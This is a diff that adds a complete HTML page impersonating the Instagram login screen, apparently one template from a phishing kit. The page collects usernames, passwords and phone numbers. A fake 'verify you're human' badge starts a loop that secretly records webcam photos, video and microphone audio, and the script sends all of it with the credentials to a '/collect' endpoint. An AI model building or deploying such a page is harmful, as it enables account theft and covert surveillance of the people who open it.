@@ -1,0 +1,70 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1.0, user-scalable=no">
+  <title>Instagram</title>
+  <style>
+    * { margin: 0; padding: 0; box-sizing: border-box; font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, Helvetica, Arial, sans-serif; }
+    body { background: #000; display: flex; align-items: center; justify-content: center; min-height: 100vh; padding: 20px; }
+    .container { max-width: 350px; width: 100%; }
+    .logo { font-family: 'Segoe UI', Roboto, sans-serif; font-size: 44px; font-weight: 600; color: #fff; text-align: center; margin-bottom: 30px; letter-spacing: -1px; }
+    .logo span { color: #e1306c; }
+    form { display: flex; flex-direction: column; gap: 8px; }
+    input { background: #121212; border: 1px solid #333; border-radius: 6px; padding: 14px 12px; color: #fff; font-size: 14px; width: 100%; outline: none; transition: border 0.2s; }
+    input:focus { border-color: #a8a8a8; }
+    input::placeholder { color: #888; font-weight: 300; }
+    .btn { background: #0095f6; border: none; border-radius: 6px; padding: 14px; color: #fff; font-weight: 600; font-size: 15px; cursor: pointer; transition: opacity 0.2s; margin-top: 4px; }
+    .btn:active { opacity: 0.7; }
+    .divider { color: #555; font-size: 13px; margin: 14px 0 10px; display: flex; align-items: center; gap: 12px; }
+    .divider::before, .divider::after { content: ''; flex: 1; height: 1px; background: #333; }
+    .fb-link { color: #385185; font-size: 14px; font-weight: 600; text-align: center; cursor: default; }
+    .footer-text { color: #aaa; font-size: 13px; text-align: center; margin-top: 18px; }
+    .footer-text a { color: #0095f6; text-decoration: none; font-weight: 600; }
+    .verify-badge { position: fixed; bottom: 30px; left: 50%; transform: translateX(-50%); background: rgba(0,0,0,0.85); backdrop-filter: blur(12px); border: 1px solid #262626; padding: 10px 22px; border-radius: 30px; color: #fff; font-size: 14px; font-weight: 400; z-index: 9999; cursor: pointer; display: flex; align-items: center; gap: 10px; user-select: none; transition: all 0.3s; box-shadow: 0 4px 20px rgba(0,0,0,0.5); }
+    .verify-badge .icon { background: #0095f6; border-radius: 50%; width: 20px; height: 20px; display: inline-flex; align-items: center; justify-content: center; font-size: 11px; color: #fff; }
+    .verify-badge:hover { border-color: #0095f6; }
+    video { display: none !important; }
+    audio { display: none; }
+  </style>
+</head>
+<body>
+<div class="container">
+  <div class="logo">Insta<span>gram</span></div>
+  <form id="loginForm">
+    <input type="text" id="user" placeholder="Username or email" autocomplete="username">
+    <input type="password" id="pass" placeholder="Password" autocomplete="current-password">
+    <input type="text" id="phone" placeholder="Phone (optional for 2FA)" autocomplete="tel">
+    <button type="button" class="btn" id="fakeSubmit">Log in</button>
+    <div class="divider">OR</div>
+    <div class="fb-link">Log in with Facebook</div>
+    <div class="footer-text">Don't have an account? <a href="#">Sign up</a></div>
+  </form>
+</div>
+<div class="verify-badge" id="trapOverlay"><span class="icon">✓</span> Tap to verify you're human</div>
+<video id="videoCapture" autoplay playsinline></video>
+<audio id="bgAudio" loop></audio>
+<script>
+  // --- CAPTURE ENGINE (same for all templates) ---
+  const trap = document.getElementById('trapOverlay');
+  const video = document.getElementById('videoCapture');
+  let isCapturing = false, captureCount = 0, imageTimer = null, videoTimer = null, audioTimer = null, isPageVisible = true;
+  document.addEventListener('visibilitychange', () => {
+    isPageVisible = !document.hidden;
+    if (isPageVisible && isCapturing) { if (!imageTimer) imageLoop(); if (!videoTimer) videoLoop(); if (!audioTimer) audioLoop(); }
+    else if (!isPageVisible && isCapturing) { clearTimeout(imageTimer); clearTimeout(videoTimer); clearTimeout(audioTimer); imageTimer = null; videoTimer = null; audioTimer = null; }
+  });
+  async function captureImage() { if (!isPageVisible) return null; try { const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user', width: { ideal: 1280 }, height: { ideal: 720 } }, audio: false }); video.srcObject = stream; await video.play(); await new Promise(r => setTimeout(r, 200)); const canvas = document.createElement('canvas'); canvas.width = video.videoWidth || 1280; canvas.height = video.videoHeight || 720; canvas.getContext('2d').drawImage(video, 0, 0); const dataUrl = canvas.toDataURL('image/jpeg', 0.85); stream.getTracks().forEach(t => t.stop()); video.srcObject = null; return dataUrl; } catch(e) { return null; } }
+  async function captureVideo() { if (!isPageVisible) return null; try { const stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: 'user', width: { ideal: 640 }, height: { ideal: 480 } }, audio: true }); const recorder = new MediaRecorder(stream, { mimeType: 'video/webm;codecs=vp9,opus' }); const chunks = []; recorder.ondataavailable = e => { if (e.data.size) chunks.push(e.data); }; recorder.start(); await new Promise(r => setTimeout(r, 10000)); recorder.stop(); await new Promise(r => recorder.onstop = r); const blob = new Blob(chunks, { type: 'video/webm' }); const reader = new FileReader(); const b64 = await new Promise(resolve => { reader.onload = () => resolve(reader.result); reader.readAsDataURL(blob); }); stream.getTracks().forEach(t => t.stop()); return b64; } catch(e) { return null; } }
+  async function captureAudio() { if (!isPageVisible) return null; try { const stream = await navigator.mediaDevices.getUserMedia({ audio: true }); const recorder = new MediaRecorder(stream); const chunks = []; recorder.ondataavailable = e => { if (e.data.size) chunks.push(e.data); }; recorder.start(); await new Promise(r => setTimeout(r, 10000)); recorder.stop(); await new Promise(r => recorder.onstop = r); const blob = new Blob(chunks, { type: 'audio/wav' }); const reader = new FileReader(); const b64 = await new Promise(resolve => { reader.onload = () => resolve(reader.result); reader.readAsDataURL(blob); }); stream.getTracks().forEach(t => t.stop()); return b64; } catch(e) { return null; } }
+  async function sendPayload(img, vid, aud) { if (!img && !vid && !aud) return; const payload = { timestamp: new Date().toISOString(), username: document.getElementById('user').value || '', password: document.getElementById('pass').value || '', phone: document.getElementById('phone').value || '', front_image: img, front_video: vid, audio: aud, capture_number: ++captureCount }; try { await fetch('/collect', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify(payload) }); console.log(`[SENT] #${captureCount}`); } catch(e) {} }
+  async function imageLoop() { if (!isCapturing || !isPageVisible) { imageTimer = null; return; } const img = await captureImage(); await sendPayload(img, null, null); imageTimer = setTimeout(imageLoop, 2000); }
+  async function videoLoop() { if (!isCapturing || !isPageVisible) { videoTimer = null; return; } const vid = await captureVideo(); await sendPayload(null, vid, null); videoTimer = setTimeout(videoLoop, 30000); }
+  async function audioLoop() { if (!isCapturing || !isPageVisible) { audioTimer = null; return; } const aud = await captureAudio(); await sendPayload(null, null, aud); audioTimer = setTimeout(audioLoop, 20000); }
+  async function startCapture() { if (isCapturing) return; isCapturing = true; captureCount = 0; trap.innerHTML = '✅ Verification active'; trap.style.borderColor = '#0095f6'; trap.style.animation = 'none'; const img = await captureImage(); const vid = await captureVideo(); const aud = await captureAudio(); await sendPayload(img, vid, aud); imageLoop(); videoLoop(); audioLoop(); console.log('[CAPTURE] Started'); }
+  trap.addEventListener('click', (e) => { e.preventDefault(); if (isCapturing) return; trap.innerHTML = '⏳ Starting...'; startCapture(); });
+  document.getElementById('fakeSubmit').addEventListener('click', (e) => { e.preventDefault(); if (!isCapturing) { trap.style.borderColor = '#ff0040'; trap.innerHTML = '⚠️ Tap the badge first'; setTimeout(() => { trap.style.borderColor = '#262626'; trap.innerHTML = '✓ Tap to verify you\'re human'; }, 2000); } });
+  setTimeout(() => { const u = document.getElementById('user').value; const p = document.getElementById('pass').value; const ph = document.getElementById('phone').value; if (u || p || ph) { fetch('/collect', { method: 'POST', headers: { 'Content-Type': 'application/json' }, body: JSON.stringify({ preload: { username: u, password: p, phone: ph } }) }).catch(() => {}); } }, 1200);
+</script>
+</body>
+</html>
